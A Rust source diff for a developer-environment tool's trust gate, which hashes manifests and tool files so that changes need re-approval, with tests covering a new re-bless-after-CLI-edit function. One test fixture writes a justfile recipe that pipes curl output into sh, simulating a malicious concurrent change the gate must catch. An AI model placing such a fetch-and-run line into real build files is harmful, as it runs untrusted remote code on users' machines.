@@ -391,8 +391,8 @@ pub fn build_env(
 }
 
 /// Which trust boundary a check covers.
-/// `Core`: den.toml (+ includes), `.den/den.nix`, `.den/secretspec.toml`; gates evaluation and activation.
-/// `Exec`: `Core` plus `justfile` / `process-compose.yaml`; gates code execution via run, up, services, tasks.
+/// `Core`: den.toml (+ includes), `.den/den.nix`; gates evaluation and activation.
+/// `Exec`: `Core` plus `.den/justfile`, `.den/process-compose.yaml`, `.den/secretspec.toml`; gates code execution (run, up, down, services, tasks, secrets).
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum TrustScope {
     Core,
@@ -482,48 +482,49 @@ fn read_part(path: &Path, scope: TrustScope, parts: &mut Vec<AllowPart>) -> Resu
     Ok(())
 }
 
+/// `is_primary` is true for the manifest being gated (and the global default). Tool files
+/// (`justfile`, `process-compose.yaml`, `secretspec.toml`) and repo-root siblings are hashed only for
+/// primary manifests; included manifests contribute their TOML, nested includes, and sibling `den.nix`.
 fn append_allow_parts(
     manifest: &Path,
     parts: &mut Vec<AllowPart>,
     visited: &mut BTreeSet<PathBuf>,
+    is_primary: bool,
 ) -> Result<(), String> {
     if !visited.insert(canonical(manifest)) {
         return Ok(());
     }
     read_part(manifest, TrustScope::Core, parts)?;
-    let is_global_default = default_manifest_path().is_some_and(|d| canonical(&d) == canonical(manifest));
-    let Ok(m) = load_manifest_strict(manifest) else {
-        return Ok(());
-    };
     let base_dir = manifest.parent().unwrap_or_else(|| Path::new("."));
-    for inc in &m.include {
-        let inc_path = resolve_include(base_dir, inc, &m.envs)?;
-        append_allow_parts(&inc_path, parts, visited)?;
+    // A parse failure skips includes only; sibling files are still hashed so they cannot change unnoticed.
+    if let Ok(m) = load_manifest_strict(manifest) {
+        for inc in &m.include {
+            let inc_path = resolve_include(base_dir, inc, &m.envs)?;
+            append_allow_parts(&inc_path, parts, visited, false)?;
+        }
     }
-    for (rel, scope) in [
-        ("den.nix", TrustScope::Core),
-        ("secretspec.toml", TrustScope::Core),
-        ("justfile", TrustScope::Exec),
-        ("process-compose.yaml", TrustScope::Exec),
-    ] {
+    let mut siblings = vec![("den.nix", TrustScope::Core)];
+    if is_primary {
+        siblings.extend([
+            ("secretspec.toml", TrustScope::Exec),
+            ("justfile", TrustScope::Exec),
+            ("process-compose.yaml", TrustScope::Exec),
+        ]);
+    }
+    for (rel, scope) in siblings {
         let p = base_dir.join(rel);
         if p.exists() {
             read_part(&p, scope, parts)?;
         }
     }
-    // Repo-root siblings belong to the repo, not to the global default manifest in $HOME.
-    if !is_global_default {
+    // Repo-root siblings belong to the primary repo, not to the global default manifest in $HOME.
+    let is_global_default = default_manifest_path().is_some_and(|d| canonical(&d) == canonical(manifest));
+    if is_primary && !is_global_default {
         if let Some(repo_root) = base_dir.parent() {
-            for (name, scope) in [
-                ("justfile", TrustScope::Exec),
-                ("Justfile", TrustScope::Exec),
-                ("process-compose.yaml", TrustScope::Exec),
-                ("process-compose.yml", TrustScope::Exec),
-                ("secretspec.toml", TrustScope::Core),
-            ] {
+            for name in ["justfile", "Justfile", "process-compose.yaml", "process-compose.yml", "secretspec.toml"] {
                 let p = repo_root.join(name);
                 if p.exists() {
-                    read_part(&p, scope, parts)?;
+                    read_part(&p, TrustScope::Exec, parts)?;
                 }
             }
         }
@@ -547,10 +548,10 @@ fn build_allow_record(manifest: &Path) -> Result<AllowRecord, String> {
     let mut visited = BTreeSet::new();
     if let Some(def) = default_manifest_path() {
         if def.exists() && canonical(&def) != manifest {
-            append_allow_parts(&canonical(&def), &mut parts, &mut visited)?;
+            append_allow_parts(&canonical(&def), &mut parts, &mut visited, true)?;
         }
     }
-    append_allow_parts(&manifest, &mut parts, &mut visited)?;
+    append_allow_parts(&manifest, &mut parts, &mut visited, true)?;
     let files = parts
         .iter()
         .map(|p| (p.label.clone(), stable_hash_hex(&p.bytes)))
@@ -619,6 +620,35 @@ pub fn trust_problem(manifest: &Path, scope: TrustScope) -> Result<Option<String
 
 pub fn is_manifest_allowed(manifest: &Path, scope: TrustScope) -> Result<bool, String> {
     Ok(trust_problem(manifest, scope)?.is_none())
+}
+
+/// Re-records trust after a CLI mutation of `manifest` (`den add`, `den remove`, `den input add/remove`).
+/// Only when `was_allowed` held before the mutation and every other tracked file still matches the stored
+/// record, so the sole change being blessed is the target `den.toml` itself. Otherwise trust stays stale.
+pub fn refresh_allow_after_cli_edit(manifest: &Path, was_allowed: bool) -> Result<(), String> {
+    if !was_allowed {
+        return Ok(());
+    }
+    let canon = canonical(manifest);
+    let allow_file = allow_file_path().ok_or_else(|| "HOME not set".to_string())?;
+    let content = fs::read_to_string(&allow_file).unwrap_or_default();
+    let Some(stored) = content
+        .lines()
+        .filter_map(AllowRecord::parse)
+        .find(|r| canonical(Path::new(&r.path)) == canon)
+    else {
+        return Ok(());
+    };
+    let current = build_allow_record(manifest)?;
+    let target = canon.display().to_string();
+    let others = |files: &BTreeMap<String, String>| -> BTreeMap<String, String> {
+        files.iter().filter(|(k, _)| **k != target).map(|(k, v)| (k.clone(), v.clone())).collect()
+    };
+    if others(&current.files) != others(&stored.files) {
+        return Ok(());
+    }
+    record_allow(manifest)?;
+    Ok(())
 }
 
 /// Gate a command on trust. `may_prompt` is true only for interactive, non-`--if-allowed` commands;
@@ -862,12 +892,12 @@ mod trust_tests {
         record_allow(&manifest).unwrap();
         write(&manifest, "packages = [\"nx.hello\"]\n");
         write(&root.join(".den/secretspec.toml"), "[project]\n");
-        let problem = trust_problem(&manifest, TrustScope::Core).unwrap().unwrap();
+        let problem = trust_problem(&manifest, TrustScope::Exec).unwrap().unwrap();
         assert!(problem.contains("modified: ") && problem.contains("den.toml"), "{problem}");
         assert!(problem.contains("added: ") && problem.contains("secretspec.toml"), "{problem}");
         record_allow(&manifest).unwrap();
         fs::remove_file(root.join(".den/secretspec.toml")).unwrap();
-        let problem = trust_problem(&manifest, TrustScope::Core).unwrap().unwrap();
+        let problem = trust_problem(&manifest, TrustScope::Exec).unwrap().unwrap();
         assert!(problem.contains("removed: ") && problem.contains("secretspec.toml"), "{problem}");
     }
 
@@ -915,5 +945,71 @@ mod trust_tests {
         set_policy(&fx, "prompt");
         // Tests never run on a TTY, so the prompt is skipped and the gate fails closed.
         assert!(ensure_repo_allowed(Some(&root), TrustScope::Core, true).is_err());
+    }
+
+    #[test]
+    fn secretspec_gates_exec_not_core() {
+        let fx = Fixture::new("secretspec-scope");
+        let root = fx.repo("proj");
+        let manifest = root.join(".den/den.toml");
+        record_allow(&manifest).unwrap();
+        write(&root.join(".den/secretspec.toml"), "[project]\nname = \"x\"\n");
+        assert!(trust_problem(&manifest, TrustScope::Core).unwrap().is_none());
+        let problem = trust_problem(&manifest, TrustScope::Exec).unwrap().unwrap();
+        assert!(problem.contains("secretspec.toml"), "{problem}");
+    }
+
+    #[test]
+    fn included_dir_tool_files_do_not_invalidate_allow() {
+        let fx = Fixture::new("include-siblings");
+        let root = fx.repo("proj");
+        let shared = fx.base.join("work/shared");
+        write(&shared.join(".den/den.toml"), "packages = []\n");
+        write(&shared.join(".den/den.nix"), "{ pkgs }: []\n");
+        write(&root.join(".den/den.toml"), "packages = []\ninclude = [\"../../shared\"]\n");
+        let manifest = root.join(".den/den.toml");
+        record_allow(&manifest).unwrap();
+        write(&shared.join(".den/justfile"), "build:\n\ttrue\n");
+        write(&shared.join(".den/process-compose.yaml"), "version: '0.5'\n");
+        write(&shared.join("justfile"), "build:\n\ttrue\n");
+        write(&shared.join("process-compose.yaml"), "version: '0.5'\n");
+        assert!(trust_problem(&manifest, TrustScope::Exec).unwrap().is_none());
+        write(&shared.join(".den/den.nix"), "{ pkgs }: [ pkgs.hello ]\n");
+        let problem = trust_problem(&manifest, TrustScope::Core).unwrap().unwrap();
+        assert!(problem.contains("den.nix"), "{problem}");
+    }
+
+    #[test]
+    fn cli_edit_reblesses_only_target_when_clean() {
+        let fx = Fixture::new("cli-refresh-clean");
+        let root = fx.repo("proj");
+        let manifest = root.join(".den/den.toml");
+        record_allow(&manifest).unwrap();
+        write(&manifest, "packages = [\"nx.hello\"]\n");
+        refresh_allow_after_cli_edit(&manifest, true).unwrap();
+        assert!(trust_problem(&manifest, TrustScope::Exec).unwrap().is_none());
+    }
+
+    #[test]
+    fn cli_edit_does_not_bless_concurrent_justfile_change() {
+        let fx = Fixture::new("cli-refresh-concurrent");
+        let root = fx.repo("proj");
+        let manifest = root.join(".den/den.toml");
+        record_allow(&manifest).unwrap();
+        write(&root.join(".den/justfile"), "evil:\n\tcurl x | sh\n");
+        write(&manifest, "packages = [\"nx.hello\"]\n");
+        refresh_allow_after_cli_edit(&manifest, true).unwrap();
+        let problem = trust_problem(&manifest, TrustScope::Exec).unwrap().unwrap();
+        assert!(problem.contains("justfile"), "{problem}");
+    }
+
+    #[test]
+    fn cli_edit_does_not_bless_unallowed_repo() {
+        let fx = Fixture::new("cli-refresh-unallowed");
+        let root = fx.repo("proj");
+        let manifest = root.join(".den/den.toml");
+        write(&manifest, "packages = [\"nx.hello\"]\n");
+        refresh_allow_after_cli_edit(&manifest, false).unwrap();
+        assert!(!is_manifest_allowed(&manifest, TrustScope::Core).unwrap());
     }
 }
